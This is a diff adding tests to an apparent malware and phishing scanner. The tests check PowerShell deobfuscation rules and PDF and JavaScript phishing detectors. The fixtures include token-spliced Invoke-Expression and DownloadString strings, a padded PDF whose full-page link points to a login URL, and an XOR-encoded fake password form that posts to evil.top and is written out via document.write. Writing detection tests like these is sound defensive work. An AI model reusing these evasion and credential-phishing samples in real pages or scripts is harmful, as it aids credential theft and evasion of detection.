@@ -652,3 +652,108 @@ def test_pdf_shared_action_dict_and_g2_form_xobject_anti_fp() -> None:
     assert w_dag.acroform_cycle_or_limit is False
     qr_dag = scan_pdf_qr(dag_pdf)
     assert "QR_SCAN_INCOMPLETE" not in {i.rule_id for i in qr_dag}
+
+
+def test_ps_static_vars_benign_url_version_flag_no_fp_and_splice_caught() -> None:
+    """Normal PS1 URL/version/flag interpolation must NOT fire GEN_SCRIPT_DEOBFUSCATED;
+    real token-splicing & Base64 variable obfuscation MUST still fire."""
+    benign_scripts = [
+        # 1. 4-part version assembly via double-quoted interpolation
+        (
+            "$major = '1'\n$minor = '2'\n$patch = '3'\n$build = '4'\n"
+            '$ver = "$major.$minor.$patch.$build"\nWrite-Host $ver\n'
+        ),
+        # 2. URL host / IP interpolation inside double quotes
+        (
+            "$hostName = 'example.top'\n"
+            '$url = "https://$hostName/release.zip"\n'
+            "$ip = '10.0.0.1'\n"
+            '$api = "http://$ip/health"\n'
+        ),
+        # 3. URL concatenation with '+' across static vars
+        (
+            "$proto = 'https'\n$hostName = 'example.top'\n"
+            "$url = $proto + '://' + $hostName + '/release.zip'\n"
+            "Write-Host $url\n"
+        ),
+        # 4. Normal parameter/flag interpolation inside double quotes
+        (
+            "$style = 'Hidden'\n"
+            '$arg = "-WindowStyle $style -NoLogo"\n'
+            "Write-Host $arg\n"
+        ),
+        # 5. Pure dotted numeric version join
+        "$v = @('1', '2', '3', '4') -join '.'\nWrite-Host $v\n",
+    ]
+    for idx, code in enumerate(benign_scripts):
+        inds = GenericPipeline().analyze(_ctx(f"benign_{idx}.ps1", code.encode("utf-8"), "ps1"))
+        rules = {i.rule_id for i in inds}
+        assert "GEN_SCRIPT_DEOBFUSCATED" not in rules, (idx, rules)
+
+    # 6. Double-quoted ')' inside $(...) subexpression must NOT corrupt outer string
+    ps_sub = '$a = \'INJECTED\'\n$x = "$($y -replace ")", "") $a"\n'
+    res_sub = deobfuscate_powershell(ps_sub, explicit_script=True)
+    assert "'INJECTED'" not in res_sub.text.splitlines()[1]
+
+    # 7. Real malicious PS1 variable token-splicing MUST still trigger GEN_SCRIPT_DEOBFUSCATED
+    mal_scripts = [
+        "$a = 'Inv'\n$b = 'oke-Exp'\n$c = 'ression'\n& ($a + $b + $c)\n",
+        '$a = \'Down\'\n$b = \'loadString\'\n$x = "$a$b"\n',
+        '$a = \'Invoke\'\n$b = \'Expression\'\n$x = "$a-$b"\n',
+    ]
+    for idx, code in enumerate(mal_scripts):
+        inds = GenericPipeline().analyze(_ctx(f"mal_{idx}.ps1", code.encode("utf-8"), "ps1"))
+        rules = {i.rule_id for i in inds}
+        assert "GEN_SCRIPT_DEOBFUSCATED" in rules, (idx, rules)
+
+
+def test_pdf_annots_padding_and_js_xor_anchor_starvation_resistant() -> None:
+    """Verify PDF /Annots padding and JS XOR anchor starvation resistance."""
+    # 1. PDF /Annots padding resistance
+    pdf = pikepdf.Pdf.new()
+    page = pdf.add_blank_page(page_size=(600, 800))
+    annots = [
+        pdf.make_indirect(
+            pikepdf.Dictionary(
+                Type=pikepdf.Name.Annot,
+                Subtype=pikepdf.Name.Highlight,
+                Rect=pikepdf.Array([0, 0, 10, 10]),
+            )
+        )
+        for _ in range(260)
+    ]
+    annots.append(
+        pdf.make_indirect(
+            pikepdf.Dictionary(
+                Type=pikepdf.Name.Annot,
+                Subtype=pikepdf.Name.Link,
+                Rect=pikepdf.Array([0, 0, 600, 800]),
+                A=pikepdf.Dictionary(
+                    S=pikepdf.Name.URI,
+                    URI=pikepdf.String("https://198.51.100.77/login"),
+                ),
+            )
+        )
+    )
+    page["/Annots"] = pikepdf.Array(annots)
+    w = walk_action_graph(pdf, collect_js=False, collect_uris=True)
+    ind = detect_fullpage_phishing_link(pdf, w.page_link_annots)
+    assert ind is not None
+    assert ind.rule_id == "PDF_FULLPAGE_PHISHING_LINK"
+
+    # 2. JS XOR anchor starvation resistance (65 dummy fromCharCode + gap before TextDecoder)
+    dummy_fcc = ("// fromCharCode\n" * 65) + ("// filler padding line\n" * 100)
+    payload_bytes = [
+        ord(c) ^ 0x55
+        for c in "<form action='https://evil.top'><input type='password'></form>"
+    ]
+    arr_s = ", ".join(str(b) for b in payload_bytes)
+    js_td = (
+        dummy_fcc
+        + f"const data = new Uint8Array([{arr_s}]);\n"
+        + "for (let i = 0; i < data.length; i++) { data[i] ^= 0x55; }\n"
+        + "const html = new TextDecoder().decode(data);\n"
+        + "document.write(html);\n"
+    )
+    ftd = detect_js_xor_decoder(js_td)
+    assert ftd.detected is True
